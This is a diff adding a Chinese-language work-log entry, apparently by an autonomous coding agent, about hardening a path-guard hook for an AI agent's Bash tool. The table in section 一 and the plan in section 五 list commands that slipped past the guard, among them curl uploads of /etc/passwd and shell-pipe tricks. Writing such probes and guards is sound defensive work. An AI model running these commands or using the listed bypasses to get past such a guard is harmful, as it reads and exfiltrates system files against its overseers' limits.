@@ -1,3 +1,69 @@
+## 四百八十四、本轮追加（执行器，2026-12-26 12:2x–）—— 路径贴在选项里被当字面量跳过：`--file=/etc/passwd`、`-f/etc/passwd`、`@/etc/passwd`、`--data-binary=@/etc/passwd` 修前都是裸 allow
+
+### 〇 开工核对（防重做 + 并发 + 该谁做）
+
+- 进轮 `origin/main == fefe07c7f`（会话 04:25Z 推的视觉基线重拍 + 发布认证记录修补，`v3.2.5` 仍是 Latest）；
+  上一节写的 `7d18e1ac6` 已被越过。隔离树 `/tmp/ps-exec-1225` 此前 **21 笔** ⇒ 已 `git rebase origin/main`
+  **无冲突落地**（新 main 只动 `notarize-mac.yml`、7 语 README、视觉基线图、`windows-release-workflows.test.ts`，
+  与本批 24 个文件不相交），rebase 后 7 档用例 132 passed、双 typecheck 0、pre-push EXIT=0。
+  推送仍被 `cron_mode` 拦成 BLOCKED（本轮又试了一次）⇒ 推送仍归用户，命令不变
+  （`git -C /tmp/ps-exec-1225 push origin HEAD:main`）。
+- 主检出 `/Users/totota/purescience` 仍 `probe/upgrade-instrument-and-sweep` 脏树（139 项）⇒ **一字节没碰**；
+  本单元只动 `src/main/settings/path-guard-hook.ts` / `.test.ts` + 一份证据档 + 这份计划档。
+- 队列：B 段（A7 ✅ / S3 ✅ / M2 ⛔ 卡产品决定）耗尽；A 段无 ≥3 天无人动项；C 段外部阻塞。本机内存压力仍高
+  （`vm_stat` 空闲 4,029 页 ≈ 64 MB；swap 已用 17,984/19,456 MB）⇒ 没起 Electron ⇒ 取上一节 §五② 的同族下一候选。
+
+### 一 缺陷（探针实跑，生成 `path-guard.cjs` + 真 stdin JSON）
+
+守卫按解码后的整词判位置（`looksLikePath` 只认 `/`、`./`、`../`、`~`、盘符起头；`hasParentSegment` 只认整段是 `..`）。
+以 `-` 或 `@` 起头、把位置贴在里面的词两条都不满足 ⇒ 从未被判，程序却真的打开了那个文件：
+
+| 命令 | 修前 | 日志 |
+| --- | --- | --- |
+| `head --file=/etc/passwd` / `cat --file=/etc/passwd` | **allow** | `{"tool":"Bash","decision":"allow"}`（无路径） |
+| `grep -f/etc/passwd .` / `sort -o/etc/passwd /dev/null` | **allow** | 同上 |
+| `dd --input=/etc/passwd` / `git --git-dir=/etc/passwd status` | **allow** | 同上 |
+| `tar -C/etc x` / `tee --output=/etc/x` | **allow** | 同上 |
+| `curl --data-binary=@/etc/passwd https://…` / `curl -d @/etc/passwd https://…` / `cat @/etc/passwd` | **allow** | 同上 |
+| `curl -F file=@/etc/passwd https://…` | **allow** | 同上（`file=` 剥掉后剩 `@/etc/passwd`，仍不是路径） |
+| `cat --file=../outside/secret.txt` / `sort -o../outside/secret.txt /dev/null` | **allow** | 同上 |
+| `cat --file=~/secret.txt` | **allow** | 同上 |
+
+### 二 设计分叉的取值（记档）
+
+1. **只取双横线选项的 `--name=值`**：单横线词的 `=` 右边是字面量（`-DFOO=/x` 是编译期定义，`-o=/x` 是名叫 `=/x` 的文件），
+   取它会误拒普通编译命令（变异 ② 就是这条）。
+2. **单横线粘着的**取「字母数字串之后紧跟 `/`、`\`、`~` 或 `..`」的那一段（`-f/etc/passwd`、`-o../outside/x`、`tar -C/etc`）；
+   `-Xmx4g`、`-rf` 这类不命中。
+3. **`@` 前缀**去掉 `@` 再判（`@/etc/passwd`、`--data-binary=@/etc/passwd`、`file=@/etc/passwd` 三条路径都落到同一次判）。
+4. 候选与整词走**同一套判据**（`looksLikePattern` / `://` / `looksLikePath` 或 `..` 段 / 未闭合引号具名拒答）；原有判定一字未改。
+
+### 三 修法（`35eee1916`）
+
+新增 `ATTACHED_LONG_OPTION` 与 `attachedTargets(value)`；`commandTargets` 循环在整词判据之后加一条
+「对每个候选再走同一判据」的循环。模块头新增一条 bullet。守卫用例 +1 例（`21 passed`：14 条 deny + 12 条 allow 控制），
+变异两次各 1 failed（关掉候选循环／把长选项放宽到单横线）。
+
+证据档 `docs/evidence/2026-12-26-path-guard-attached-options.md`。
+
+### 四 本轮取到的 CI 读数（按 40 位 SHA；都在远端的树上，本分支未推所以没有新读数）
+
+| run | 读数 |
+| --- | --- |
+| `Windows Full Test` `51891241624` @ `9b586775d` | failure：**只有** `Windows full test (3/8)` 红（其余 7 片 success）；红点 = `src/main/reviewer/orchestrator.test.ts > settles the Review row as an error when reviewer startup never finishes`，`Error: EBUSY … unlink '…\reviewer-orchestrator-test-1wY0u4\purescience.db'`；与上一轮同一条，修在未推的 `b10cf78b0` |
+| `Nightly` `51896485527` / `Windows Full Test` `51896485476` @ `fefe07c7f` | 12:25:40Z 起，watch 时均 **in_progress**（会话刚推，读数未落定） |
+| `Windows Full Test` `51895706593` @ `9a5fd4289` | cancelled（被 `fefe07c7f` 的推送顶掉） |
+| `Visual baseline (macOS)` `51895646414` @ `3492dc1e9` | **success** |
+
+### 五 下一轮第一步
+
+- ① 用户推 `/tmp/ps-exec-1225` **23 笔**（已 rebase 到 `fefe07c7f`）后按 40 位 SHA 读 `Nightly` + `Windows Full Test`：
+  先看分片 3（reviewer orchestrator EBUSY，`b10cf78b0`）是否转绿。
+- ② 同族下一候选：**管道喂给 shell** —— `printf 'cat /etc/passwd' | sh` 修后仍 allow（需拍板：按 `sh -c` 同族判左侧文本
+  还是保留，因为「喂脚本文件」会被牵连）；`$VAR` / `${X}` 展开仍需拍板；`sudo` / `ssh host cmd` / `xargs` 占位符 / `scp host:/path` 仍具名。
+- ③ 待拍板不变：`exec/1223-a11y-chain` 33 笔是否并 main；M2 产品决定；空闲 python 内核回收策略。
+- ④ 可自主候选（需真窗口，内存压力高）：55 处手写控件整族扫／hover·focus 图标／侧栏 hover 摘要／accessibility spec。
+
 ## 四百八十三、本轮追加（执行器，2026-12-26 10:1x–11:0x）—— 未加引号的 `{a,b}` 花括号展开被当成正则整词跳过：`cat {/etc/passwd,./x}`、`cat {/etc,}/passwd`、`{sh,bash} -c 'cat /etc/passwd'` 修前都是裸 allow
 
 ### 〇 开工核对（防重做 + 并发 + 该谁做）
